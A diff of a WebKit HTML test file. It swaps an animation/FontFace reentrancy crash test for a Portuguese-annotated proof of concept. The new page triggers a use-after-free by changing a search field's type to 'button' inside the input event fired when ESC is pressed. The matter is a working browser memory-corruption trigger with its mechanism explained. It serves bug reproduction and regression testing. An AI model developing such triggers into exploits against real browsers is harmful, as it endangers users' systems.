@@ -1,48 +1,74 @@
 <!DOCTYPE html>
 <html>
 <head>
-<style>
-#target { display:block; width:120px; height:40px; contain:strict; font-family:Helvetica; font-size:24px; text-decoration-line:underline; }
-</style>
+<meta charset="utf-8">
+<title>UAF via ESC em search field</title>
 </head>
 <body>
-<div id="target"></div>
-<pre id="log"></pre>
+<p><b>Instruções (importante):</b></p>
+<ol>
+  <li>Use um <b>teclado físico</b> (não o virtual do console).</li>
+  <li>Clique dentro do campo abaixo para garantir foco.</li>
+  <li>Pressione <b>ESC</b> (Escape).</li>
+</ol>
+<p><b>Resultado esperado:</b> crash (SIGSEGV / guard page) ou assertion do WebKit.
+   Se sobreviver, veja o painel de diagnóstico abaixo.</p>
+
+<input id="host" type="search" value="some text" style="width: 300px;">
+
+<pre id="log" style="font-family: monospace; font-size: 12px; max-height: 200px; overflow: auto; background: #eee; padding: 8px; margin-top: 12px;"></pre>
+
 <script>
+(function () {
+    const host = document.getElementById('host');
+    const log = document.getElementById('log');
+    let mutated = false;
+    let escSeen = false;
+    let inputFired = false;
 
-const target = document.getElementById("target");
-const family = "CommitStylesReentrant";
-target.style.fontFamily = `"${family}", Helvetica`;
+    function append(msg) {
+        log.textContent += '[' + performance.now().toFixed(1) + 'ms] ' + msg + '\n';
+    }
 
-const oldEffect = new KeyframeEffect(target, [
-    { textDecorationThickness: "from-font", backgroundColor: "rgb(1, 2, 3)", borderTopWidth: "1px", letterSpacing: "1px", wordSpacing: "2px" },
-    { textDecorationThickness: "7px",       backgroundColor: "rgb(4, 5, 6)", borderTopWidth: "7px", letterSpacing: "7px", wordSpacing: "8px" },
-], { duration: 1000, fill: "none" });
-const animation = new Animation(oldEffect, document.timeline);
-animation.play();
-animation.finish();
+    // 1. Caminho crítico: durante o `input` event (disparado sincronamente por
+    //    SearchInputType::handleKeydownEvent -> setValue("", DispatchChangeEvent)),
+    //    mutar o type destrói o SearchInputType enquanto TextFieldInputType::setValue
+    //    ainda está na pilha. Após o `input` handler retornar, a linha
+    //    `didSetValueByUserEdit()` será chamada em `this` já liberado ? UAF.
+    host.addEventListener('input', function () {
+        if (mutated) return;
+        mutated = true;
+        inputFired = true;
+        append('input event fired -> mutating type to "button"');
+        host.type = 'button';
+        append('mutation done (host.type = ' + host.type + ')');
+    }, { once: true });
 
-const face = new FontFace(family, 'local("PingFang SC")', { style: "normal", weight: "400", unicodeRange: "U+4E00-4E00" });
-document.fonts.add(face);
-face.loaded;
+    // 2. Diagnóstico: confirma que o ESC chega como U+001B no keydown.
+    //    Se `keyIdentifier` estiver vazio ou diferente, o caminho do SearchInputType
+    //    não será acionado — e é isso que queremos detectar caso não haja crash.
+    host.addEventListener('keydown', function (e) {
+        if (e.key === 'Escape' || e.keyCode === 27) {
+            escSeen = true;
+            append('keydown ESC: key=' + JSON.stringify(e.key) +
+                   ' keyCode=' + e.keyCode +
+                   ' keyIdentifier=' + JSON.stringify(e.keyIdentifier));
+        }
+    }, true);
 
-let reentered = false;
-Object.defineProperty(FontFace.prototype, "then", {
-    configurable: true,
-    get() {
-        if (reentered)
-            return undefined;
-        reentered = true;
-        oldEffect.setKeyframes([]);
-        return undefined;
-    },
-});
+    // 3. Foco inicial (recomenda-se ainda clicar no campo antes de pressionar ESC).
+    host.focus();
+    host.select();
 
-try {
-    animation.commitStyles();
-} catch (e) { }
-
-document.getElementById("log").textContent = "PASS if this did not crash.";
+    // 4. Painel resumo: atualizado se o runtime sobreviver.
+    setInterval(function () {
+        log.dataset.state =
+            'mutated=' + mutated +
+            ' escSeen=' + escSeen +
+            ' inputFired=' + inputFired +
+            ' type=' + host.type;
+    }, 250);
+})();
 </script>
 </body>
 </html>
